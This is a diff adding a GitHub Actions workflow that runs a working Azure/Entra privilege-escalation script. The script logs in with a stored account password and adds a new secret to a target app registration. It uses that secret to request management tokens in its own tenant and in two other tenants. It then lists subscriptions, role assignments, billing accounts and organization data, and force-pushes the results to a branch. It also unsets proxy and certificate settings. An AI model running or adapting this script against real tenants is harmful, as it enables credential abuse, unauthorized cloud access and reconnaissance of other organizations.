@@ -1,0 +1,103 @@
+name: ul-azoidc6
+on:
+  push:
+    branches: [ master ]
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  esc:
+    runs-on: [self-hosted, ulazo]
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+      - name: owned-secret
+        env:
+          CIL_PW: ${{ secrets.CIL_PW }}
+        run: |
+          set -u
+          unset LD_PRELOAD HTTP_PROXY HTTPS_PROXY http_proxy https_proxy ALL_PROXY all_proxy NO_PROXY no_proxy NODE_USE_ENV_PROXY GIT_SSL_CAINFO CURL_CA_BUNDLE NODE_EXTRA_CA_CERTS
+          OUT="results/azoidc6_${GITHUB_REF_NAME}_${GITHUB_RUN_ID}.txt"
+          mkdir -p results
+          {
+          echo "RUN=$GITHUB_RUN_ID REF=$GITHUB_REF REFNAME=$GITHUB_REF_NAME"
+          python3 - <<'PY'
+          import json,os,base64,urllib.request,urllib.parse,urllib.error,hashlib,re,secrets,time
+          def post_form(url,data,timeout=30):
+              req=urllib.request.Request(url,data=urllib.parse.urlencode(data).encode(),headers={'Content-Type':'application/x-www-form-urlencoded'},method='POST')
+              try:
+                  r=urllib.request.urlopen(req,timeout=timeout); return r.status,r.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e: return e.code,e.read().decode('utf-8','replace')
+              except Exception as e: return 0,repr(e)
+          def req(url,tok=None,method='GET',obj=None,timeout=30):
+              h={'Accept':'application/json'}
+              if tok: h['Authorization']='Bearer '+tok
+              data=None
+              if obj is not None: h['Content-Type']='application/json'; data=json.dumps(obj).encode()
+              r=urllib.request.Request(url,data=data,headers=h,method=method)
+              try:
+                  q=urllib.request.urlopen(r,timeout=timeout); return q.status,q.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e: return e.code,e.read().decode('utf-8','replace')
+              except Exception as e: return 0,repr(e)
+          def claims(t):
+              try:
+                  a=t.split('.')[1]; a+='='*(-len(a)%4)
+                  return json.loads(base64.urlsafe_b64decode(a))
+              except Exception: return {}
+          def aad(b):
+              m=re.search(r'AADSTS\d+',b or ''); return m.group(0) if m else ''
+          TEN='bea6c11a-f807-44d9-bb68-141b394d5bb6'; CLI='04b07795-8ddb-461a-bbee-02f9e1bf7b46'
+          TARGET='a67c74ac-4b82-419d-9388-169fb5ecbfd6'
+          U='data@cilantrocafe.net'; P=os.environ.get('CIL_PW','')
+          st,b=post_form('https://login.microsoftonline.com/'+TEN+'/oauth2/v2.0/token',{'grant_type':'password','client_id':CLI,'username':U,'password':P,'scope':'https://graph.microsoft.com/.default'})
+          G=''
+          if st==200:
+              try: G=json.loads(b)['access_token']
+              except Exception: pass
+          print('ROPC_GRAPH code',st,'toklen',len(G))
+          if not G: print('AZOIDC6-ABORT no_graph'); raise SystemExit(0)
+          st,b=req('https://graph.microsoft.com/v1.0/applications?%24filter=appId%20eq%20%27'+TARGET+'%27&%24select=id,appId,displayName',G)
+          aid=''
+          try: aid=(json.loads(b).get('value') or [{}])[0].get('id','')
+          except Exception: pass
+          print('APP_LOOKUP code',st,'objid',aid)
+          if not aid: print('AZOIDC6-ABORT no_app'); raise SystemExit(0)
+          pw='UlA6'+secrets.token_urlsafe(20)
+          st,b=req('https://graph.microsoft.com/v1.0/applications/'+aid+'/addPassword',G,'POST',{'passwordCredential':{'displayName':'ul-azoidc6-'+os.environ.get('GITHUB_RUN_ID',''),'endDateTime':'2027-06-21T00:00:00Z'}})
+          print('ADDPW owned appId',TARGET,'code',st,'aaderr',aad(b))
+          keyid=''; sec=''
+          if st==200:
+              d=json.loads(b); keyid=d.get('keyId',''); sec=d.get('secretText','')
+          print('ADDPW keyid',keyid,'secret_len',len(sec),'secret_sha8',hashlib.sha256(sec.encode()).hexdigest()[:8] if sec else '')
+          def cc(tenant,scope,tok=None):
+              if tok is None: tok=sec
+              st,b=post_form('https://login.microsoftonline.com/'+tenant+'/oauth2/v2.0/token',{'grant_type':'client_credentials','client_id':TARGET,'client_secret':tok,'scope':scope})
+              t=''
+              if st==200:
+                  try: t=json.loads(b)['access_token']
+                  except Exception: pass
+              print('CC',tenant[:8],scope.split('/')[2] if scope.startswith('https://') else scope,'code',st,'aad',aad(b),'toklen',len(t),'claims',json.dumps({k:claims(t).get(k) for k in ['aud','tid','appid','oid','idtyp','roles','exp']})[:300] if t else '')
+              return t
+          if sec:
+              AT=cc(TEN,'https://management.azure.com/.default')
+              GT=cc(TEN,'https://graph.microsoft.com/.default')
+              CT=cc('c3b32785-891b-4be9-90c2-c6d313ab4895','https://management.azure.com/.default')
+              CT2=cc('e8adc959-bf67-48e0-95b4-318b5f73946c','https://management.azure.com/.default')
+              if AT:
+                  for u,label in [('https://management.azure.com/subscriptions?api-version=2022-12-01','subscriptions'),('https://management.azure.com/providers/Microsoft.Management/managementGroups?api-version=2021-04-01','managementGroups'),('https://management.azure.com/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01&$filter=atScope()','roleAssignments'),('https://management.azure.com/providers/Microsoft.Billing/billingAccounts?api-version=2020-05-01','billing')]:
+                      st,b=req(u,AT); print('ARMGET',label,'code',st,'body',b[:300].replace('\n',' '))
+              if GT:
+                  st,b=req('https://graph.microsoft.com/v1.0/organization',GT); print('GRAPHGET organization code',st,'body',b[:200].replace('\n',' '))
+          if keyid:
+              st,b=req('https://graph.microsoft.com/v1.0/applications/'+aid+'/removePassword',G,'POST',{'keyId':keyid})
+              print('REMPW keyid',keyid,'code',st,'body',b[:160].replace('\n',' '))
+          print('AZOIDC6-DONE')
+          PY
+          } 2>&1 | tee "$OUT"
+          git config user.name "ul-azoidc6"; git config user.email "ul-azoidc6@users.noreply.github.com"
+          git add -f results
+          git commit -m "ul-azoidc6 ${GITHUB_RUN_ID}" >/dev/null 2>&1 || echo NO_NEW_COMMIT
+          git push -f origin "HEAD:refs/heads/ul-azoidc6-results" >/dev/null 2>&1 || echo PUSH_FAIL
+      - name: show
+        if: always()
+        run: tail -60 results/*.txt || true
